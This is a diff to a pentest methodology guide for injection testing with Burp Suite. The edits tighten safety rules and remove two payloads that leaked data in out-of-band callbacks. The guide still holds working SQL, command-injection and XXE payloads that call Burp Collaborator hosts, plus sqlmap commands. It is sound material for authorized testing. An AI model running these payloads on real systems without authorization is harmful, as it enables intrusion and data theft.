@@ -34,6 +34,11 @@ destroy data, take down the service, or hit a third party. Discipline is not opt
 - **Minimal proof.** A single value (`version()`, `@@version`, a `1+1=2` boolean, one Collaborator
   interaction, `id` output truncated to the first line) is proof. Do not exfiltrate real user data,
   do not dump tables, do not retain PII.
+- **Out-of-band probes carry a fixed non-PII marker only.** Any DNS/HTTP callback label must be a
+  static, meaningless token you chose in advance (e.g. `ci-probe-7a3f`). **Never** interpolate
+  `$(whoami)`, `@@version`, a hostname, an env var, or any system/user data into the OOB label — that
+  turns a reach-confirmation into data exfiltration, which this methodology forbids. Prove the
+  channel exists; do not use it to carry data out.
 - **Respect rate limits.** Fuzzing and blind/time-based extraction generate volume. Throttle
   Intruder, keep concurrency low (see `.claude/skills/burp-suite/references/03-repeater-and-intruder.md`
   → *Resource pool, throttling, delay, and concurrency*), and stop the instant you have proof.
@@ -46,6 +51,9 @@ destroy data, take down the service, or hit a third party. Discipline is not opt
 - **No DoS.** Heavy time-delays, `WAITFOR` loops, `SLEEP` fan-out, ReDoS, and billion-laughs style
   payloads can take the service down. Use the *shortest* delay that is statistically distinguishable
   (a few seconds), one request at a time.
+- **Stay in scope.** Injection can pivot the server into making requests (OOB SQLi, `xp_dirtree`,
+  template/EL RCE). Keep every callback aimed at your own Collaborator and never chain into internal
+  services, cloud metadata, or out-of-scope hosts. If a sink reaches out of scope, stop and document.
 - **Record everything.** Keep the exact request/response pair, the payload, the timestamp, and which
   parameter carried it. A clean audit trail protects you and makes the report writable.
 
@@ -78,7 +86,7 @@ The same loop applies to every interpreter below. The differences are only in th
 |------|-----------|-----------|
 | Discover the request, edit one parameter at a time | Proxy → Repeater | `burp-suite/references/02-proxy-and-target.md`, `03-repeater-and-intruder.md` |
 | Fuzz a parameter across a payload list, auto-grep results | Intruder (Sniper) + Grep-Match | `burp-suite/references/03-repeater-and-intruder.md` |
-| Blind / out-of-band confirmation | Collaborator | `burp-suite/references/04-scanner-and-dast.md` |
+| Blind / out-of-band confirmation | Collaborator | `burp-suite/references/04-scanner-and-dast.md`, `08-tools-and-utilities.md` |
 | Automated first-pass detection & triage | Scanner (Pro) | `burp-suite/references/04-scanner-and-dast.md` |
 | High-speed / stateful fuzzing | Turbo Intruder | `burp-suite/references/03-repeater-and-intruder.md`, `06-extensions.md` |
 
@@ -91,6 +99,7 @@ messages to fully blind, inference-only cases. Work down the ladder: in-band →
 (boolean/time) → out-of-band.
 
 PortSwigger Web Security Academy: <https://portswigger.net/web-security/sql-injection>
+PortSwigger SQLi cheat sheet (per-DBMS syntax): <https://portswigger.net/web-security/sql-injection/cheat-sheet>
 OWASP: <https://owasp.org/www-community/attacks/SQL_Injection> and the
 SQL Injection Prevention Cheat Sheet
 <https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html>
@@ -189,19 +198,22 @@ proves it. Repeated multi-second sleeps at volume degrade the service — do not
 ### Out-of-band SQLi (OAST)
 
 If the query executes but neither reflects data nor times reliably, trigger a DNS/HTTP callback to
-**your** Burp Collaborator payload. This is the cleanest blind proof and is non-destructive.
+**your** Burp Collaborator payload. This is the cleanest blind proof and is non-destructive. Use a
+**fixed non-PII marker** as the subdomain label — do **not** prepend `@@version`, a username, or any
+extracted value to the callback host; that would exfiltrate data. Proving one DNS hit is enough.
 
 ```
 MSSQL:      '; exec master..xp_dirtree '\\<COLLAB-ID>.oastify.com\a'--
 Oracle:     ' UNION SELECT EXTRACTVALUE(xmltype('<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % p SYSTEM "http://<COLLAB-ID>.oastify.com/">%p;]>'),'/l') FROM dual--
-PostgreSQL: (via copy/large_object where permitted) 
-MySQL:      ' UNION SELECT LOAD_FILE(CONCAT('\\\\',(SELECT @@version),'.<COLLAB-ID>.oastify.com\\a'))--   (Windows/UNC, feature-dependent)
+PostgreSQL: (via COPY ... FROM PROGRAM / large_object where permitted — feature-dependent)
+MySQL:      ' UNION SELECT LOAD_FILE('\\\\<COLLAB-ID>.oastify.com\\a')--   (Windows/UNC, feature-dependent)
 ```
 
 Generate the payload from **Burp → Collaborator** (`Copy to clipboard`), paste your unique subdomain
 in place of `<COLLAB-ID>.oastify.com`, and poll for interactions. A single DNS hit confirms
 execution. See `.claude/skills/burp-suite/references/04-scanner-and-dast.md` →
-*Out-of-band detection with Burp Collaborator*.
+*Out-of-band detection with Burp Collaborator* (and `08-tools-and-utilities.md` for the Collaborator
+client).
 
 ### Burp workflow for SQLi
 
@@ -228,21 +240,23 @@ point at everything.
 sqlmap -r request.txt -p vulnerable_param \
        --batch \
        --level 2 --risk 1 \          # keep risk low: risk>1 includes OR-based / time-based writes
-       --technique=BEUST \           # drop 'S' (stacked queries) to avoid destructive statements
+       --technique=BEUT \            # B,E,U,T only — omit 'S' (stacked) and 'Q' to avoid write/destructive paths
        --dbs                         # enumerate DB *names* only as proof; stop there
 ```
 
 Scope discipline for sqlmap:
 
 - **Never** run `--os-shell`, `--os-pwn`, `--file-write`, `--sql-shell` with destructive statements,
-  or `--dump-all` against a live third-party target. `--dbs` / `--current-db` / `--current-user`
-  are sufficient proof of impact.
+  `--eval` with side effects, or `--dump`/`--dump-all` against a live third-party target.
+  `--dbs` / `--current-db` / `--current-user` / `--banner` are sufficient proof of impact.
 - Keep `--risk 1` and avoid stacked-query techniques (exclude `S` from `--technique`) so it never
   issues destructive SQL on its own.
-- Add `--delay` / `--time-sec` conservatively and `--threads 1` to respect rate limits.
-- Only run it against the **single confirmed parameter** in scope; `--crawl`/`--forms` across a site
-  can wander out of scope and generate volume.
+- Add `--delay` / `--time-sec` conservatively and `--threads 1` to respect rate limits; do not use
+  `-o`/optimization flags that fan out requests.
+- Only run it against the **single confirmed parameter** in scope; `--crawl`/`--forms`/`--batch` with
+  broad targets can wander out of scope and generate volume.
 - Route through Burp for logging/scope enforcement: `--proxy=http://127.0.0.1:8080`.
+- Point `--dns-domain`/OAST features only at a domain you control, and only to confirm the channel.
 
 ---
 
@@ -250,7 +264,8 @@ Scope discipline for sqlmap:
 
 NoSQL databases (MongoDB, CouchDB, etc.) are injectable too, usually via **operator injection**
 (smuggling query operators like `$ne`, `$gt`, `$regex`) or **syntax/JavaScript injection** (e.g.
-`$where`, `mapReduce`). Common in JSON APIs and login forms.
+`$where`, `mapReduce`). Common in JSON APIs and login forms — a high-value class for a
+login/registration/account app.
 
 PortSwigger: <https://portswigger.net/web-security/nosql-injection>
 OWASP Testing Guide: Testing for NoSQL Injection
@@ -308,6 +323,9 @@ Boolean confirmation via `$where` / server-side JS (read-only oracle; keep expre
   (`.claude/skills/burp-suite/references/03-repeater-and-intruder.md`).
 - **Intruder**: fuzz an operator list (`$ne`, `$gt`, `$lt`, `$regex`, `$where`, `$exists`) into one
   position; grep for auth-success / data markers.
+- **Auth-bypass tie-in**: NoSQL operator injection is a common login-bypass on account apps — pair
+  with `.claude/skills/burp-suite/references/05-auth-and-session-testing.md` and
+  `references/05-authentication-session-jwt.md`.
 
 ---
 
@@ -322,7 +340,7 @@ Look for:
 - **Raw / literal escape hatches**: Sequelize `sequelize.query(...)`,
   `sequelize.literal(userInput)`; Django `.extra()`, `.raw()`, `RawSQL()`, `.annotate()` with raw
   fragments; Hibernate/JPA string-built HQL/JPQL; ActiveRecord `where("col = #{...}")` string
-  interpolation; GORM `db.Raw(...)`, `.Where(fmt.Sprintf(...))`.
+  interpolation; GORM `db.Raw(...)`, `.Where(fmt.Sprintf(...))`; Prisma `$queryRawUnsafe(...)`.
 - **Operator/where-object injection** (ORM equivalent of NoSQL operator injection): passing a raw
   JSON filter straight into the query builder so an attacker supplies `{"$gt": ""}` /
   `{"id": {"gt": 0}}`.
@@ -339,7 +357,8 @@ sort=(CASE WHEN 1=1 THEN name ELSE id END)   -> if ordering changes, the clause 
 ```
 
 Remediation to cite: parameter binding / prepared statements, allow-listing column names for
-sort/filter, and avoiding raw-SQL escape hatches with untrusted input.
+sort/filter, and avoiding raw-SQL escape hatches with untrusted input. Where source is in scope,
+corroborate with `sast-configuration` / `security-sast` (grep for the raw-query sinks above).
 
 ---
 
@@ -384,13 +403,15 @@ Inline confirmation with a benign, unique marker so you can distinguish injectio
 ### Blind command injection (OAST)
 
 If output is not returned, confirm out-of-band. Prefer a **DNS** callback (works even when outbound
-HTTP is filtered) to **your** Collaborator payload — this is non-destructive and unambiguous:
+HTTP is filtered) to **your** Collaborator payload — this is non-destructive and unambiguous. The
+callback label must be a **fixed non-PII marker** you chose in advance; **do not** interpolate
+`$(whoami)`, the hostname, or any system/user value into the domain, which would exfiltrate data.
 
 ```
-& nslookup <COLLAB-ID>.oastify.com &
-; curl http://<COLLAB-ID>.oastify.com/ ;
-`ping -c 1 <COLLAB-ID>.oastify.com`
-$(nslookup $(whoami).<COLLAB-ID>.oastify.com)     # exfiltrate ONLY a harmless token like a username to prove read
+& nslookup ci-probe-7a3f.<COLLAB-ID>.oastify.com &
+; curl http://<COLLAB-ID>.oastify.com/ci-probe-7a3f ;
+`ping -c 1 ci-probe-7a3f.<COLLAB-ID>.oastify.com`
+$(nslookup ci-probe-7a3f.<COLLAB-ID>.oastify.com)     # fixed marker only — a single DNS hit proves execution
 ```
 
 A time-based fallback (short delay only, one request — no loops):
@@ -407,8 +428,9 @@ serial to avoid DoS.
 ### Burp workflow for command injection
 
 - **Repeater**: inject one separator at a time; use a unique echo marker; observe reflected output.
-- **Collaborator**: paste your unique payload into DNS/HTTP exfil forms; poll for interactions
-  (`.claude/skills/burp-suite/references/04-scanner-and-dast.md`).
+- **Collaborator**: paste your unique payload into DNS/HTTP callback forms; poll for interactions
+  (`.claude/skills/burp-suite/references/04-scanner-and-dast.md`,
+  `08-tools-and-utilities.md`).
 - **Intruder**: fuzz a separator+command list into the parameter; grep for the marker or the
   `uid=`/`Directory of` signature.
 - **Scanner (Pro)**: OS command injection (including blind, via Collaborator) is a built-in active
@@ -443,7 +465,7 @@ ${{<%[%'"}}%\.
 
 If any form renders `49` (or throws a template-specific error), a template engine is evaluating
 input. Reflected `49` = evaluation; a raw `{{7*7}}` echoed back = probably just XSS/reflection, not
-SSTI.
+SSTI (test it as XSS instead — see `references/07-xss-and-client-side.md`).
 
 ### Step 2 — Identify the engine
 
@@ -498,7 +520,9 @@ Untrusted input reaching an LDAP filter (common in enterprise login/search). Bre
 lets you alter the boolean logic — classically to bypass authentication or widen a search.
 
 PortSwigger: <https://portswigger.net/web-security/ldap-injection>
-OWASP: <https://owasp.org/www-community/attacks/LDAP_Injection>
+OWASP: <https://owasp.org/www-community/attacks/LDAP_Injection> and the LDAP Injection Prevention
+Cheat Sheet
+<https://cheatsheetseries.owasp.org/cheatsheets/LDAP_Injection_Prevention_Cheat_Sheet.html>
 
 Detection — inject filter metacharacters and watch for errors or changed result sets:
 
@@ -525,7 +549,8 @@ username, confirms it. Keep it read-only — LDAP *modify* operations are out of
 confirmation.
 
 Burp: fuzz the metacharacter/payload list with Intruder into the login/search parameter; compare
-result counts and lengths.
+result counts and lengths. Tie login-bypass findings back to
+`references/05-authentication-session-jwt.md`.
 
 ---
 
@@ -565,7 +590,7 @@ position at a time.
 
 The `Host` header (and `X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, absolute request URI,
 double `Host`) is user-controllable and often trusted for building absolute URLs, cache keys, and
-**password-reset links** — the highest-impact case.
+**password-reset links** — the highest-impact case for a login/registration/account app.
 
 PortSwigger: <https://portswigger.net/web-security/host-header>
 
@@ -590,11 +615,12 @@ Host: <COLLAB-ID>.oastify.com
 with a poisoned `Host`/`X-Forwarded-Host`, and check whether the reset email link points at your
 Collaborator domain. That single observation confirms the flaw — **do not** poison another user's
 reset and **do not** capture a real user's token. Cross-reference the auth/reset methodology in
-`.claude/skills/burp-suite/references/05-auth-and-session-testing.md`.
+`.claude/skills/burp-suite/references/05-auth-and-session-testing.md` and
+`references/05-authentication-session-jwt.md`.
 
-Also test for **routing-based SSRF via Host** and **web cache poisoning** where the host reflects
-into a cached response — but keep cache-poisoning proofs to your own request/cache-buster so you do
-not poison the cache for real users.
+Also test for **routing-based SSRF via Host** (`references/08-server-side-vulns.md`) and **web cache
+poisoning** where the host reflects into a cached response — but keep cache-poisoning proofs to your
+own request/cache-buster so you do not poison the cache for real users.
 
 Burp: Repeater to manipulate the header; Collaborator to catch the callback; Param Miner
 (extension) to discover which unkeyed headers the app honours
@@ -644,13 +670,14 @@ encodings; Scanner flags header/CRLF injection actively.
 - **Header injection generally** — `User-Agent`, `Referer`, `X-Forwarded-For` reaching SQL/log/OS
   sinks (log injection, second-order SQLi via logs).
 - **XML / XXE** — XML parsers resolving external entities (file read / SSRF / OOB). Confirm with an
-  OOB entity to your Collaborator; read a harmless file only.
+  OOB entity to your Collaborator carrying a fixed marker; read a harmless file only. Full
+  methodology in `references/08-server-side-vulns.md`.
 - **SSI (Server-Side Includes)** — `<!--#exec cmd="id"-->` style in `.shtml`; confirm with a benign
-  echo/date directive.
+  echo/date directive (`<!--#echo var="DATE_LOCAL"-->`), not `cmd=`.
 - **Expression Language (EL/OGNL/SpEL)** — Java frameworks (Struts, Spring); `${7*7}`/`%{7*7}`
   evaluation; treat escalation like SSTI (prove eval, don't run destructive commands).
 - **GraphQL injection** — query/argument injection into downstream SQL/NoSQL; introspect the schema,
-  then test resolver arguments as ordinary injection sinks.
+  then test resolver arguments as ordinary injection sinks. See `references/09-api-and-graphql.md`.
 - **Second-order / stored injection** — payload stored now, executed later in a different context;
   tag each payload with a unique marker so you can trace where it detonates.
 
@@ -663,7 +690,7 @@ A strong injection report contains:
 - **Location**: exact URL, HTTP method, and the specific parameter/header/field.
 - **Type**: injection class and, for SQLi/SSTI, the DBMS/engine identified.
 - **Proof**: the *minimal* confirming request/response pair (boolean pair, timing pair, or one
-  Collaborator interaction) — redact any incidental sensitive data.
+  Collaborator interaction with a fixed marker) — redact any incidental sensitive data.
 - **Impact**: what an attacker could achieve (data read, auth bypass, RCE), stated as reachable
   without having exploited it destructively.
 - **Remediation**: parameterised queries / prepared statements, safe ORM APIs, input allow-listing,
@@ -671,8 +698,14 @@ A strong injection report contains:
   validating/normalising the `Host` header. Link the relevant OWASP cheat sheet.
 - **Reproduction**: numbered steps a triager can follow in Repeater.
 
+Take the finding through `references/12-triage-verification-reporting.md` (verify, minimise, rate,
+report) and tick the injection rows in `references/13-master-checklist.md`.
+
 Cross-references:
 `.claude/skills/burp-suite/references/03-repeater-and-intruder.md` (Repeater/Intruder),
 `.claude/skills/burp-suite/references/04-scanner-and-dast.md` (Scanner + Collaborator),
+`.claude/skills/burp-suite/references/08-tools-and-utilities.md` (Collaborator client),
 `references/01-authorization-and-scope.md` (RoE),
-`references/03-attack-surface-mapping.md` (finding the sinks).
+`references/03-attack-surface-mapping.md` (finding the sinks),
+`references/08-server-side-vulns.md` (XXE / SSRF via Host),
+`references/09-api-and-graphql.md` (GraphQL argument injection).
